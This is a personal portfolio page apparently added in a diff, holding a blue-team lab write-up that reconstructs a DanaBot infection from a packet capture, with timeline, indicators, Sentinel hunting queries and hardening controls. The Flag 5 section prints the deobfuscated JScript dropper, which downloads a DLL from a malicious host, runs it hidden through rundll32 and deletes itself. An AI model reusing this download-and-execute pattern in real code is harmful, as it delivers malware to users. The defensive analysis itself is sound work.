@@ -1,0 +1,288 @@
+<!DOCTYPE html>
+<html lang="en-AU">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DanaBot – a JavaScript dropper to a DLL from one pcap</title>
+<meta name="description" content="A CyberDefenders network forensics lab: a fake login page delivers an obfuscated JavaScript dropper that downloads and runs DanaBot through rundll32, reconstructed in Wireshark and webcrack, with Defender hunting queries and hardening steps.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<script>try{var t=localStorage.getItem("theme");if(t==="light"||t==="dark")document.documentElement.setAttribute("data-theme",t)}catch(e){}</script>
+<link rel="stylesheet" href="../style.css">
+<script src="../theme.js" defer></script>
+<script src="../toc.js" defer></script>
+</head>
+<body class="write-up">
+
+<!-- build:nav -->
+<nav class="site-nav" aria-label="Main">
+  <div class="wrap">
+    <a class="nav-mark" href="../">Hanqin<span>Lyu</span></a>
+    <div class="nav-links">
+      <a href="../projects.html">Architecture</a>
+      <a href="../labs.html" aria-current="page">Write-ups</a>
+      <a href="../certifications.html">Certifications</a>
+      <a href="../index.html#about">About</a>
+      <a href="mailto:hello@hanqinlyu.com">Contact</a>
+      <span class="nav-actions">
+        <a class="btn btn-secondary btn-sm" href="../Hanqin_Lyu_Cloud_Security_Engineer_Resume.pdf">Resume ↓</a>
+        <button class="theme-toggle" type="button" aria-label="Switch colour theme">
+          <svg class="icon-moon" viewBox="0 0 24 24" aria-hidden="true"><path d="M20 14.5A8 8 0 1 1 9.5 4a6.5 6.5 0 0 0 10.5 10.5z"/></svg>
+          <svg class="icon-sun" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2.5v2M12 19.5v2M4.6 4.6l1.4 1.4M18 18l1.4 1.4M2.5 12h2M19.5 12h2M4.6 19.4L6 18M18 6l1.4-1.4"/></svg>
+        </button>
+      </span>
+    </div>
+  </div>
+</nav>
+<!-- /build:nav -->
+
+<header class="hero" style="padding-bottom:48px;">
+  <div class="wrap">
+    <div class="eyebrow">Write-up / Network forensics</div>
+    <h1 class="trim trim-on-load" style="max-width:24ch;">DanaBot – a JavaScript dropper to a DLL from one pcap</h1>
+    <p class="lede">A workstation browsed to a <strong>login.php</strong> that served no login page – only an obfuscated JavaScript file. Deobfuscated, the script downloads <strong>resources.dll</strong>, runs it hidden through <strong>rundll32.exe</strong> and deletes itself. VirusTotal confirms the DLL as <strong>DanaBot</strong>.</p>
+    <div class="badge-row">
+      <span class="badge azure">Wireshark</span>
+      <span class="badge azure">webcrack</span>
+      <span class="badge azure">VirusTotal</span>
+      <span class="badge azure">T1059.007</span>
+      <span class="badge azure">T1105</span>
+      <span class="badge azure">T1218.011</span>
+      <span class="badge azure">T1070.004</span>
+    </div>
+    <div class="meta-row">
+      <span><time datetime="2026-12-05">5 Dec 2026</time></span>
+      <span>·</span>
+      <span>CyberDefenders</span>
+      <span>·</span>
+      <span>Medium</span>
+    </div>
+  </div>
+</header>
+
+<section class="section" id="summary" data-toc="Summary">
+  <div class="wrap">
+    <div class="section-head">
+      <h2>Summary</h2>
+      <p>Nothing broke in from outside: the victim pulled the malware in. So initial access is the victim's earliest suspicious outbound request, and the timeline matters more than traffic volume.</p>
+    </div>
+    <div class="note-box">
+      <ul class="fact-list">
+        <li><strong>Source:</strong> <a href="https://cyberdefenders.org/blueteam-ctf-challenges/danabot/">CyberDefenders – DanaBot</a>.</li>
+        <li><strong>Evidence:</strong> one pcap, about 80% plain HTTP, analysed in Wireshark; the exported script deobfuscated locally with webcrack.</li>
+        <li><strong>Root cause:</strong> a user ran a JavaScript file downloaded from a dynamic-DNS host, and Windows Script Host executed it.</li>
+        <li><strong>Impact:</strong> DanaBot running on 10.2.14.101 from <code>%TEMP%</code>, with the dropper gone from disk.</li>
+        <li><strong>ATT&amp;CK:</strong> T1204.002 user execution, T1059.007 JavaScript, T1027 obfuscation, T1036 masquerading, T1105 ingress tool transfer, T1218.011 rundll32, T1564.003 hidden window, T1070.004 file deletion.</li>
+        <li><strong>Handling:</strong> the script was only opened as text; hash searches only on VirusTotal, no uploads.</li>
+      </ul>
+    </div>
+
+    <h3 class="sub-head" id="timeline">Timeline</h3>
+    <p class="table-note" style="margin-top:0;">Frame numbers in the pcap. Each flag links to the step that found it.</p>
+    <ol class="flag-timeline">
+      <li>
+        <time class="ft-time">Frame 6</time>
+        <span class="ft-role">Delivery</span>
+        <p><strong>10.2.14.101</strong> (Edge 121, it-IT) requests <code>portfolio.serveirc.com/login.php</code> at 62.173.142.148 – the first HTTP request in the capture.</p>
+        <span class="ft-flags"><a class="flag-chip" href="#flag-2">Flag 2</a><a class="flag-chip" href="#flag-3">Flag 3</a></span>
+      </li>
+      <li>
+        <time class="ft-time">Frame 11</time>
+        <span class="ft-role">Download</span>
+        <p>The reply is <code>application/octet-stream</code> with <code>attachment; filename=allegato_708.js</code>: obfuscated JavaScript.</p>
+        <a class="flag-chip" href="#flag-4">Flag 4</a>
+      </li>
+      <li class="is-attacker">
+        <time class="ft-time">–</time>
+        <span class="ft-role">Execution</span>
+        <p>The user runs the script; Windows Script Host fetches the second stage.</p>
+        <a class="flag-chip" href="#flag-5">Flag 5</a>
+      </li>
+      <li>
+        <time class="ft-time">Frame 250</time>
+        <span class="ft-role">Stage 2</span>
+        <p><code>GET /resources.dll</code> from <strong>soundata.top</strong>, behind Cloudflare at 188.114.97.3.</p>
+        <span class="ft-flags"><a class="flag-chip" href="#flag-3">Flag 3</a><a class="flag-chip" href="#flag-5">Flag 5</a></span>
+      </li>
+      <li class="is-attacker">
+        <time class="ft-time">–</time>
+        <span class="ft-role">Payload</span>
+        <p>The DLL is saved to <code>%TEMP%</code> and started with <code>rundll32.exe /B …,start</code> in a hidden window; the script deletes itself. VirusTotal: DanaBot, 57/71.</p>
+        <span class="ft-flags"><a class="flag-chip" href="#flag-5">Flag 5</a><a class="flag-chip" href="#flag-6">Flag 6</a></span>
+      </li>
+    </ol>
+
+    <h3 class="sub-head">Indicators</h3>
+    <div class="table-scroll" role="region" aria-label="Indicators of compromise" tabindex="0">
+      <table class="stack-table">
+        <thead><tr><th>Indicator</th><th>Type</th><th>Role</th></tr></thead>
+        <tbody>
+          <tr><td>10.2.14.101</td><td>IP</td><td>Victim workstation</td></tr>
+          <tr><td>portfolio.serveirc[.]com/login.php → 62.173.142.148</td><td>URL / IP</td><td>Initial access: a dynamic-DNS (No-IP) host</td></tr>
+          <tr><td>allegato_708.js<br>SHA-256 847b4ad90b1daba2d9117a8e05776f3f902dda593fb1252289538acf476c4268</td><td>File</td><td>Stage 1 JavaScript dropper</td></tr>
+          <tr><td>soundata[.]top/resources.dll</td><td>URL</td><td>Stage 2 download, fronted by Cloudflare</td></tr>
+          <tr><td>resources.dll<br>MD5 e758e07113016aca55d9eda2b0ffeebe</td><td>File</td><td>DanaBot DLL</td></tr>
+          <tr><td>rundll32.exe /B %TEMP%\&lt;random&gt;,start from wscript.exe</td><td>Command line</td><td>Execution of the DLL</td></tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="analysis" data-toc="Analysis">
+  <div class="wrap">
+    <div class="section-head">
+      <h2>Analysis</h2>
+      <p>I triaged the capture, separated noise from candidates, let the timeline decide which came first, then extracted and deobfuscated the dropper. Each step has its filter, what it showed and the screenshot from my analysis.</p>
+    </div>
+    <div class="prose">
+      <article class="flag-step" id="flag-1">
+        <h3><span class="flag-chip">Flag 1</span> Triage: a plain-text capture</h3>
+        <p><strong>Statistics → Protocol Hierarchy</strong> showed about 80% HTTP and very little TLS. Content is visible, <strong>Export Objects</strong> will work, and byte-heavy HTTP probably carries file downloads.</p>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-2">
+        <h3><span class="flag-chip">Flag 2</span> Separating noise from candidates</h3>
+        <p><strong>Statistics → HTTP → Requests</strong>, grouped by host. SSDP multicast to 239.255.255.250, <code>msftconnecttest.com</code> and <code>ocsp.digicert.com</code> are normal Windows background traffic. 2 hosts stand out: <strong>portfolio.serveirc.com</strong>, a free and anonymous dynamic-DNS subdomain, and <strong>soundata.top</strong>, a cheap TLD serving a DLL directly.</p>
+        <div class="evidence">
+          <img src="images/danabot/01-http-requests-by-host.jpg" alt="Wireshark HTTP requests grouped by host" loading="lazy">
+          <p class="diagram-caption">HTTP requests by host.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-3">
+        <h3><span class="flag-chip">Flag 3</span> The timeline decides which came first</h3>
+        <pre class="code-block" tabindex="0"><code>http.request</code></pre>
+        <p><strong>Frame 6</strong>, the first HTTP request in the capture, is <code>GET /login.php</code> to 62.173.142.148 – the initial access. <strong>Frame 250</strong> is <code>GET /resources.dll</code> from 188.114.97.3, the second stage. That address is Cloudflare's, so blocking the IP is useless and risks collateral damage: block the domain.</p>
+        <div class="evidence">
+          <img src="images/danabot/02-http-request-timeline.jpg" alt="http.request filter: frame 6 GET /login.php, frame 250 GET /resources.dll" loading="lazy">
+          <p class="diagram-caption">Frame 6 comes first; frame 250 fetches the DLL.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-4">
+        <h3><span class="flag-chip">Flag 4</span> A login page that is really a download</h3>
+        <p><strong>Follow → HTTP Stream</strong> on frame 6. The response is <code>Content-Type: application/octet-stream</code> with <code>Content-disposition: attachment; filename=allegato_708.js</code> – <em>allegato</em> is Italian for attachment, matching the victim's <code>Accept-Language: it-IT</code>. The body starts <code>function _0x23c2(){var _0xac67d2=[…</code>: the obfuscator.io pattern of hex identifiers and a rotated string array.</p>
+        <div class="evidence">
+          <img src="images/danabot/03-follow-stream-js.jpg" alt="Follow HTTP Stream: octet-stream response with filename allegato_708.js and obfuscated JavaScript" loading="lazy">
+          <p class="diagram-caption">The URL says login page; the headers say file download.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-5">
+        <h3><span class="flag-chip">Flag 5</span> Deobfuscating the dropper</h3>
+        <p>I exported the script with <strong>File → Export Objects → HTTP</strong> – Wireshark saved it as <code>login.php</code> and removed the chunked encoding, so the hash is of the real file – then ran <code>npx webcrack@latest</code> locally and cross-checked with the obfuscator.io deobfuscator. Reconstructed logic, with names made readable:</p>
+        <pre class="code-block" tabindex="0"><code>var path = new ActiveXObject("Scripting.FileSystemObject").GetSpecialFolder(2) // %TEMP%
+           + "\\" + randomName;
+var http = WScript.CreateObject("MSXML2.XMLHTTP");
+http.Open("GET", "http://soundata[.]top/resources.dll", false);
+http.Send();
+if (http.Status == 200) {
+  var s = WScript.CreateObject("ADODB.Stream");
+  s.Open(); s.Type = 1;
+  s.Write(http.ResponseBody); s.Position = 0;
+  s.SaveToFile(path, 2);
+  s.Close();
+  WScript.CreateObject("Wscript.Shell")
+         .Run("rundll32.exe /B " + path + ",start", 0, true); // 0 = hidden
+}
+new ActiveXObject("Scripting.FileSystemObject").DeleteFile(WScript.ScriptFullName);</code></pre>
+        <p><code>WScript</code> exists only under Windows Script Host, which runs a double-clicked <code>.js</code> file. The DLL is launched through the signed <code>rundll32.exe</code> at the export <code>start</code>, and the script deletes itself, so disk triage finds the DLL but not the dropper.</p>
+        <div class="evidence">
+          <img src="images/danabot/05-js-hash-webcrack.jpg" alt="webcrack run decoding the _0x23c2 string array, and the SHA-256 of login.php" loading="lazy">
+          <p class="diagram-caption">webcrack decodes the string array.</p>
+        </div>
+        <div class="evidence">
+          <img src="images/danabot/04-deobfuscated-js.jpg" alt="Deobfuscated logic: download resources.dll, save to Temp, run with rundll32, delete itself" loading="lazy">
+          <p class="diagram-caption">The deobfuscated dropper.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-6">
+        <h3><span class="flag-chip">Flag 6</span> Hashing and threat intel</h3>
+        <p><strong>Stage 1:</strong> the script, SHA-256 <code>847b4ad9…c4268</code>, is flagged by 32/60 vendors, but the popular label is <code>downloader.sload/formbook</code>, not DanaBot. Generic downloaders are reused across campaigns, so name the family from the payload, not the dropper.</p>
+        <p><strong>Stage 2:</strong> <code>resources.dll</code>, MD5 <code>e758e07113016aca55d9eda2b0ffeebe</code>, is 57/71 with the label <code>trojan.danabot/krypt</code> – DanaBot confirmed. It carries the original name <code>WndResizerApp.exe</code>, is an unusually large 11.37 MB and is tagged <code>detect-debug-environment</code>, <code>long-sleeps</code> and <code>checks-cpu-name</code>: sandbox evasion.</p>
+        <div class="evidence">
+          <img src="images/danabot/06-vt-js.jpg" alt="VirusTotal for the JavaScript: 32/60, label downloader.sload/formbook" loading="lazy">
+          <p class="diagram-caption">The dropper on VirusTotal.</p>
+        </div>
+        <div class="evidence">
+          <img src="images/danabot/07-dll-md5.jpg" alt="md5sum of resources.dll" loading="lazy">
+          <p class="diagram-caption">The DLL's MD5, computed locally.</p>
+        </div>
+        <div class="evidence">
+          <img src="images/danabot/08-vt-dll.jpg" alt="VirusTotal for the DLL: 57/71, trojan.danabot/krypt, 11.37 MB" loading="lazy">
+          <p class="diagram-caption">The DLL on VirusTotal: DanaBot.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="response" data-toc="Response and hardening">
+  <div class="wrap">
+    <div class="section-head">
+      <h2>Response and hardening</h2>
+      <p>DanaBot ran on the workstation, so treat it as compromised rather than cleaning up a single file.</p>
+    </div>
+    <div class="prose">
+      <h3>Respond</h3>
+      <ol>
+        <li>Isolate 10.2.14.101.</li>
+        <li>Block <code>serveirc.com</code> and <code>soundata.top</code> by domain – not the Cloudflare IP – and add both file hashes as custom indicators.</li>
+        <li>Collect the DLL from <code>%TEMP%</code>; the dropper is already gone, so rely on the pcap and the hash for stage 1.</li>
+        <li>Run the hunts below across the estate for other hosts that ran the same chain.</li>
+      </ol>
+
+      <h3>Detect it in Microsoft Sentinel</h3>
+      <p>Hunting starting points written against the Defender XDR schema, not tuned rules, and not run against this lab:</p>
+      <p><strong>Script host starting rundll32 on a Temp DLL – the core behaviour</strong></p>
+      <pre class="code-block" tabindex="0"><code>DeviceProcessEvents
+| where InitiatingProcessFileName in~ ("wscript.exe", "cscript.exe")
+| where FileName =~ "rundll32.exe"
+| where ProcessCommandLine has @"\Temp\"
+| project Timestamp, DeviceName, AccountName,
+          InitiatingProcessCommandLine, ProcessCommandLine</code></pre>
+      <p><strong>Scripts downloaded by a browser</strong></p>
+      <pre class="code-block" tabindex="0"><code>DeviceFileEvents
+| where ActionType == "FileCreated"
+| where FileName endswith ".js" or FileName endswith ".jse" or FileName endswith ".vbs"
+| where InitiatingProcessFileName in~ ("msedge.exe", "chrome.exe", "firefox.exe")
+| project Timestamp, DeviceName, FileName, FolderPath, FileOriginUrl, SHA256</code></pre>
+      <p><strong>Known infrastructure</strong></p>
+      <pre class="code-block" tabindex="0"><code>DeviceNetworkEvents
+| where RemoteUrl has_any ("serveirc.com", "soundata.top") or RemoteIP == "62.173.142.148"
+| project Timestamp, DeviceName, InitiatingProcessFileName, RemoteUrl, RemoteIP</code></pre>
+
+      <h3>Harden</h3>
+    </div>
+    <div class="table-scroll" role="region" aria-label="Hardening controls" tabindex="0">
+      <table class="stack-table">
+        <thead><tr><th>Control</th><th>How</th><th>Breaks the chain at</th></tr></thead>
+        <tbody>
+          <tr><td>Stop scripts launching downloads</td><td>ASR rule <em>Block JavaScript or VBScript from launching downloaded executable content</em></td><td>Flag 5</td></tr>
+          <tr><td>Open scripts, don't run them</td><td>Change the <code>.js</code> and <code>.jse</code> file association to Notepad by GPO</td><td>Flag 5</td></tr>
+          <tr><td>Watch dynamic DNS</td><td>Block or monitor No-IP, DuckDNS and similar domains at the proxy</td><td>Flags 3 and 4</td></tr>
+        </tbody>
+      </table>
+    </div>
+    <div class="related-box" style="margin-top:28px;">
+      <p>Lab: <a href="https://cyberdefenders.org/blueteam-ctf-challenges/danabot/">DanaBot on CyberDefenders</a>. More write-ups: <a href="../labs.html">all write-ups</a>.</p>
+    </div>
+  </div>
+</section>
+
+<footer class="site-footer">
+  <div class="wrap">
+    <p><a href="../labs.html">← Back to all write-ups</a></p>
+  </div>
+</footer>
+
+</body>
+</html>
